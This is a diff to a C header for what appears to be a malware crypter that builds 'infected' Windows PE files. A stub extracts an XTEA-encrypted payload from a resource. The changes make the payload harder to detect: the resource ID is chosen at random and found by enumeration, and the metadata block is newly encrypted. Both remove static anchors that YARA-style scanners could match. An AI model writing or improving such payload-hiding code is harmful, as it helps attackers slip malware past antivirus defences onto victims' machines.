@@ -2,6 +2,7 @@
 #define PE_BUILDER_H
 
 #include <Windows.h>
+#include <stddef.h>
 
 /*
  * ==========================================================================
@@ -11,16 +12,17 @@
  *  The resource holds the ENCODED blob (2x blobSize bytes); blobSize below
  *  is the DECODED (raw XTEA) size. Stub decodes via EntropyDecode.
  *
- *  RT_RCDATA integer ID is chosen per-build (CryptGenRandom, range 0x100..0x7EFF)
- *  and patched into stub.bin at g_PayloadResIdMarker before the resource is written.
- *  Default unpatched marker value is 101 (local debug of raw stub.bin).
+ *  RT_RCDATA integer ID is chosen per-build (CryptGenRandom, range 0x100..0x7EFF).
+ *  The Stub finds the payload by enumerating RT_RCDATA entries instead of carrying
+ *  the ID — no build-time marker and no fixed ID in the output.
  *
  *  Written by BuildInfectedPE (Engine/PeBuilder.c).
  *  Read by GetPayloadFromResource (Stub/Payload.c).
  *
  *  magic = key_salt[0]^key_salt[1]^key_salt[2]^key_salt[3]
  *  No fixed constant → Stub locates the block by verifying the XOR invariant.
- *  No static YARA anchor possible.
+ *
+ *  exportArg..flags are encrypted with Xtea_CryptMetadata (see the macros below).
  *
  *  kMagicOffset = sizeof(PAYLOAD_METADATA) - sizeof(DWORD) = 276
  * ==========================================================================
@@ -52,6 +54,14 @@ typedef struct _PAYLOAD_METADATA {
 
 static_assert(sizeof(PAYLOAD_METADATA) == 280,
     "PAYLOAD_METADATA size mismatch — a field was added/removed without updating all consumers");
+
+/* Sensitive tail of the block is encrypted with Xtea_CryptMetadata: everything
+ * from exportArg through flags.  key_salt and magic stay plaintext — they are
+ * what the Stub uses to locate the block and derive the key. */
+#define METADATA_ENC_OFFSET  ((DWORD)offsetof(PAYLOAD_METADATA, exportArg))
+#define METADATA_ENC_LENGTH  ((DWORD)(offsetof(PAYLOAD_METADATA, magic) - offsetof(PAYLOAD_METADATA, exportArg)))
+static_assert(METADATA_ENC_OFFSET == 36 && METADATA_ENC_LENGTH == 240,
+    "metadata encryption window moved — update the Stub-side decrypt call");
 
 #ifdef __cplusplus
 extern "C" {
